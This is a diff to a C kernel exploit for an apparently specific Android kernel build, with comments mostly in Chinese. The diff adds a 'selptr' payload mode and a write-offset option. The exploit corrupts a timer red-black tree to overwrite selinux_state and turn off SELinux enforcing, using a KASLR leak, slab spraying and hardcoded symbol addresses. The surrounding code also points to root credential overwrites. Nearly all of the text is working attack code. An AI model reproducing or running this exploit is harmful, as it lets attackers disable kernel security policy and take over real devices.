@@ -172,6 +172,13 @@
 
 /* ---------------- 链接期符号（nm.all.txt） ---------------- */
 #define SELINUX_STATE_STATIC 0xffffffc00b3159e0ULL   /* PJA110 5.15.197 selinux_state */
+
+/*
+ * sel 非零写（mode 6，-t 0）的写值不再是固定 static：写值 = 受害 slab 页基址
+ * page（8KB 对齐 -> +0 enforcing=0 / +1 checkreqprot 可能脏 / +2 initialized 非零 /
+ *  +3..+7 policycap 脏，H3 之后由修复步骤清），页内容由 payload 自构造，
+ * 让 cleanup_timerqueue 的第二轮删除安全收尾（详见 build_payload_selptr）。
+ */
 #define SYS_EXIT_TP_FUNCS    0xffffffc00afd1a28ULL  /* __tracepoint_sys_exit + 0x40 */
 #define ROOT_USER_STATIC     0xffffffc00adc2f80ULL
 #define INIT_USER_NS_STATIC  0xffffffc00afc1190ULL
@@ -465,6 +472,7 @@ static _Atomic long g_send_bytes[SPRAY_THREADS];
 static _Atomic int g_burst, g_stop_spray, g_spray_tids[SPRAY_THREADS];
 static int g_page_id_alloc, g_page_id_free;   /* --page-alloc-id / --page-free-id */
 static int g_attempts = 1;                    /* --attempts：test/sel/vr 重试次数 */
+static int g_sel_off = -7;                      /* -t：selinux_state 写偏移（s8，默认 -7） */
 /*
  * 【为什么默认从 4 改成 1】
  * 参考实现 exploit/timer.c 开头写得很清楚：
@@ -2701,6 +2709,65 @@ static void build_payload_usernode(unsigned char *buf, unsigned long long page,
 }
 
 /*
+ * sel 非零写 payload（mode 6，-t 0）：写入值 = 受害 slab 页基址 page（8KB 对齐）。
+ *
+ * 为什么用页基址当 pc：
+ *   1) page 8KB 对齐 => 低 13 位为 0，落到 selinux_state 的字节：
+ *        +0 enforcing = 0x00
+ *        +1 checkreqprot = (bits13..15)<<5（可能非零，脏；之后修复步骤清）
+ *        +2 initialized = (page>>16)&0xff（非零即 true；1/256 概率为 0）
+ *        +3..+7 = policycap[0..4]（地址高位，非零，H3，之后修复）
+ *   2) rb_erase 分支（node->rb_left=target、node->rb_right=0）：
+ *        *(target) = pc = page
+ *        parent = page & ~3 = page
+ *        __rb_change_child(node=vnode, new=target, parent=page, root)：
+ *          若 *(page+0x10) == vnode -> *(page+0x10) = target
+ *          否则                    -> *(page+0x08) = target
+ *   3) cleanup_timerqueue 是 while(rb_leftmost) 循环：删掉本节点后
+ *      rb_leftmost = rb_next(vnode) = parent = page，会再删一轮 (node=page)。
+ *      所以页首要预先摆好一个“第二轮 node”（偏移 0）：
+ *        page+0x00 = page  -> RB_EMPTY_NODE(page) => rb_next(page)=NULL，
+ *                             rb_leftmost 清空，循环干净结束（只触发一次
+ *                             WARN_ON_ONCE，要求 panic_on_warn=0）
+ *        page+0x08 = 0     -> 第一轮 rb_next(vnode) 不会往别处爬
+ *        page+0x10 = vnode -> 第一轮 __rb_change_child 走 rb_left 分支，
+ *                             保住 page+0x08=0；第二轮 erase(page) 时
+ *                             child=0、tmp=target，再写一次 *(target)=page，
+ *                             结果一致。
+ *   页面偏移 0..0x18 与任何 node 偏移（264k+120 >= 0x78）不重叠。
+ */
+static void build_payload_selptr(unsigned char *buf, unsigned long long page,
+				 unsigned long long vnode,
+				 unsigned long long target)
+{
+	size_t noff = (size_t) (vnode - page);
+
+	memset(buf, 0, SOCKBUF);
+	/* 第二轮 cleanup 用的页首 node（偏移 0） */
+	*(unsigned long long *) (buf + 0x00) = page;
+	*(unsigned long long *) (buf + 0x08) = 0;
+	*(unsigned long long *) (buf + 0x10) = vnode;
+	/* 受害 node：pc = page、rb_right = 0、rb_left = target */
+	if (noff + 0x18 <= SOCKBUF) {
+		*(unsigned long long *) (buf + noff + 0x00) = page;
+		*(unsigned long long *) (buf + noff + 0x08) = 0;
+		*(unsigned long long *) (buf + noff + 0x10) = target;
+	}
+	/* 其余槽位也摆成同一形状（默认只 arm 一个 timer，用不到；防御性） */
+	for (int k = 0; k <= OBJ_PER_SLAB - 1; k++) {
+		size_t c = (size_t) (KITIMER_SIZE * (unsigned) k + NODE_OFF);
+
+		if (c == noff)
+			continue;
+		if (c + 0x18 > SOCKBUF)
+			break;
+		*(unsigned long long *) (buf + c + 0x00) = page;
+		*(unsigned long long *) (buf + c + 0x08) = 0;
+		*(unsigned long long *) (buf + c + 0x10) = target;
+	}
+}
+
+/*
  * 【地址关系必须记住：写入值就是 pc】
  *   rb_erase 执行的是 str x10, [x9]
  *     x10 = node->__rb_parent_color = 我们写的 pc
@@ -3220,7 +3287,8 @@ static void run_plant(unsigned long long target, int mode,
 			 * device, while the image mapping is writable .bss.
 			 */
 			if (target == 0)
-				target = SELINUX_STATE_STATIC + g_slide - 7;
+				target = SELINUX_STATE_STATIC + g_slide +
+				(unsigned long long) (long long) g_sel_off;
 		}
 		for (int i = 0; i < nrec; i++)
 			if (ptrs[i] >= base && ptrs[i] < 0xffffffc000000000ULL)
@@ -3260,6 +3328,25 @@ static void run_plant(unsigned long long target, int mode,
 			return;
 		}
 
+		/*
+		 * selptr（-t 0）的写值 = slab 页基址，字节 +2 = (page>>16)&0xff；
+		 * 内核读 bool 只看 bit0（Clang: ldrb+and #1），偶数会让 initialized=0
+		 * （之后 /proc/self/attr/current 返 bare name、policycap 全 0）。
+		 * 当页 bit16=0 时直接跳过这轮（此时子进程还卡在 timer_go 上，
+		 * kill+waitpid 是干净的正常退出），换下一个 plant 重试。
+		 */
+		if (mode == 6 && !((V >> 16) & 1ULL)) {
+			logf("[-] plant%d selptr: page=%#llx byte2 偶 "
+			     "(bit16=0) -> initialized 会为 0，跳过重试\n",
+			     tag, V & ~0x1fffULL);
+			trace_stop();
+			kill(T, SIGKILL);
+			waitpid(T, NULL, 0);
+			release_go();
+			res->retry = 1;
+			return;
+		}
+
 		{
 			size_t off = (size_t) ((V & 0x1fff) + NODE_OFF);
 
@@ -3289,7 +3376,7 @@ static void run_plant(unsigned long long target, int mode,
 		 * ⇒ 子进程下次 current_cred() 解引用空指针 ⇒ panic。
 		 * 这就是 mode 4 每次必死的原因（不是概率问题）。
 		 */
-		if (mode >= 2 && mode <= 5) {
+		if (mode >= 2 && mode <= 6) {
 			unsigned long long slab = V & ~0x1fffULL;
 			size_t pb = (size_t) ((V & 0x1000ULL) ? 0x1000 : 0);
 
@@ -3331,6 +3418,13 @@ static void run_plant(unsigned long long target, int mode,
 			} else if (mode == 5) {
 				build_payload_m5(payload + PBASE, slab, target, V,
 						 g_m5_task);
+			} else if (mode == 6) {
+				unsigned long long vnode = V + NODE_OFF;
+
+				build_payload_selptr(payload + PBASE, slab,
+						     vnode, target);
+				logf("[selptr] value=%#llx vnode=%#llx "
+				     "target=%#llx\n", slab, vnode, target);
 			} else {
 				build_payload_all(payload + PBASE, slab, target);
 			}
@@ -3588,8 +3682,9 @@ static void run_plant(unsigned long long target, int mode,
 			res->m5_pred = (int) (m5_pick(V, 0) * KITIMER_SIZE);
 		}
 		logf("[+] plant%d write mode=%s target=%#llx\n", tag,
-		     mode == 2 ? "fake" : (mode == 4 ? "gridptr" :
-				   (mode == 5 ? "m5" : "zero")),
+		     mode == 2 ? "fake" : (mode == 6 ? "selptr" :
+				   (mode == 4 ? "gridptr" :
+				   (mode == 5 ? "m5" : "zero"))),
 		     target);
 	}
 
@@ -5639,8 +5734,9 @@ static int stage_write(unsigned long long target, int mode, const char *what,
 		memset(&r, 0, sizeof(r));
 		logf("[+] stage %s target=%#llx mode=%s attempt=%d/%d\n", what,
 		     target, mode == 3 ? "usernode" :
-		     (mode == 4 ? "gridptr" : (mode == 5 ? "m5" :
-						(mode == 2 ? "fake" : "zero"))),
+		     (mode == 6 ? "selptr" : (mode == 4 ? "gridptr" :
+		     (mode == 5 ? "m5" :
+		     (mode == 2 ? "fake" : "zero")))),
 		     a, max_attempts);
 		run_plant(target, mode, &r, raw);
 		if (r.ok) {
@@ -5706,20 +5802,30 @@ static int sel_mode(unsigned char *raw)
 
 	/*
 	 * 0 = sentinel: run_plant() resolves it to
-	 * SELINUX_STATE_STATIC + slide - 7 once the trace leak has produced the
+	 * SELINUX_STATE_STATIC + slide + g_sel_off once the trace leak has produced the
 	 * KASLR slide.  No linear-map alias delta is involved.
 	 */
+	int wmode = (g_sel_off == 0) ? 6 : 0;  /* -t 0 -> 非零 selptr payload */
+	char ctx[160];
+
 	target = 0;
 	logf("=== sel: clear selinux enforcing ===\n");
-	logf("  target=slide-relative selinux_state-7 (resolved after the leak)\n");
+	logf("  target=slide-relative selinux_state%+d payload=%s (resolved after the leak)\n",
+	      g_sel_off, wmode == 6 ? "selptr" : "zero");
 	for (int a = 0; a < 6; a++) {
 		int ev;
 
-		if (stage_write(target, 0, "selinux", raw, 1, NULL) != 0)
+		if (stage_write(target, wmode, "selinux", raw, 1, NULL) != 0)
 			continue;
 		ev = selinux_enforce();
 		logf("  enforce=%d\n", ev);
 		if (ev == 0) {
+			ctx[0] = 0;
+			if (read_first_line("/proc/self/attr/current", ctx,
+					    sizeof ctx) >= 0 && ctx[0])
+				logf("  context=%s\n", ctx);
+			else
+				logf("[!] /proc/self/attr/current 读失败（initialized 可能仍为 0）\n");
 			logf("[+] PROVEN: selinux permissive\n");
 			return 0;
 		}
@@ -6674,7 +6780,7 @@ static int root_mode(unsigned char *raw)
 					: ((k == S_FAKE || k == S_UROOT) ? 1 : 3);
 
 		if (st[k].alias == 1)
-			tgt = ALIAS_SELINUX_STATE - 7;
+			tgt = (ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off);
 		else if (st[k].alias == 2)
 			tgt = ALIAS_SYS_EXIT_FUNCS;
 		else if (st[k].alias == 3)
@@ -7393,8 +7499,8 @@ retry_leak:
 			int ev2;
 
 			logf("[+] selinux plant %d/6 target=%#llx\n", a + 1,
-			     ALIAS_SELINUX_STATE - 7);
-			if (stage_write(ALIAS_SELINUX_STATE - 7, 0, "selinux", raw,
+			     (ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off));
+			if (stage_write((ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off), 0, "selinux", raw,
 					1, NULL) != 0) {
 				logf("[-] selinux plant miss\n");
 				drain_pool();
@@ -8700,7 +8806,7 @@ int main(int argc, char **argv)
 				sel_ok = 1;
 		if (!sel_ok) {
 			fprintf(stderr,
-				"selinux-only build; usage: %s [--page-alloc-id N] sel\n",
+				"selinux-only build; usage: %s [--page-alloc-id N] [-t OFF] sel\n",
 				argv[0]);
 			return 2;
 		}
@@ -8972,6 +9078,19 @@ int main(int argc, char **argv)
 			g_base_override = strtoull(argv[i + 1], NULL, 16);
 		else if (!strcmp(argv[i], "--attempts"))
 			g_attempts = atoi(argv[i + 1]);
+		else if (!strcmp(argv[i], "-t") && argv[i + 1]) {
+			long v = strtol(argv[i + 1], NULL, 0);
+
+			if (v < -128 || v > 255) {
+				fprintf(stderr,
+					"-t: offset must fit in 8 bits (got %s)\n",
+					argv[i + 1]);
+				return 2;
+			}
+			if (v > 127)
+				v -= 256;	/* u8 写法：249 == -7 */
+			g_sel_off = (int) v;
+		}
 		else if (!strcmp(argv[i], "--settle"))
 			g_settle_ms = atoi(argv[i + 1]);
 		else if (!strcmp(argv[i], "--layout"))
@@ -9108,7 +9227,7 @@ int main(int argc, char **argv)
 		logf("\n  MemTotal=%llu KB\n", mem_total_kb());
 		logf("  base (固定) = %#llx   -> pfn = (VA - base) >> 12\n", g_base);
 		logf("  vr      alias = %#llx\n", ALIAS_SYS_EXIT_FUNCS);
-		logf("  selinux alias = %#llx\n", ALIAS_SELINUX_STATE - 7);
+		logf("  selinux alias = %#llx\n", (ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off));
 		logf("  init_cred     = %#llx\n", ALIAS_INIT_CRED);
 		return 0;
 	}
@@ -9226,6 +9345,16 @@ int main(int argc, char **argv)
 	}
 	if (argc > 1 && !strcmp(argv[1], "vr"))
 		return vr_mode(raw);
+	/*
+	 * Options may come before the verb ("-t N sel", "--page-alloc-id N sel"):
+	 * the sel-only gate above accepts "sel" anywhere in argv, so honour it here
+	 * instead of requiring argv[1] == "sel".
+	 */
+	if (argc > 1) {
+		for (int i = 1; i < argc; i++)
+			if (!strcmp(argv[i], "sel"))
+				return sel_mode(raw);
+	}
 	if (argc > 1 && !strcmp(argv[1], "sel"))
 		return sel_mode(raw);
 	/*
@@ -9265,7 +9394,7 @@ int main(int argc, char **argv)
 		logf("  task->cred 写入点 = %#llx\n",
 		     task ? task + OFF_TASK_CRED : 0ULL);
 		logf("  vr target         = %#llx\n", ALIAS_SYS_EXIT_FUNCS);
-		logf("  selinux target    = %#llx\n", ALIAS_SELINUX_STATE - 7);
+		logf("  selinux target    = %#llx\n", (ALIAS_SELINUX_STATE + (unsigned long long) (long long) g_sel_off));
 		logf("  panic_on_warn     = %#llx\n", ALIAS_PANIC_ON_WARN);
 		logf("  panic 读数        = ");
 		{
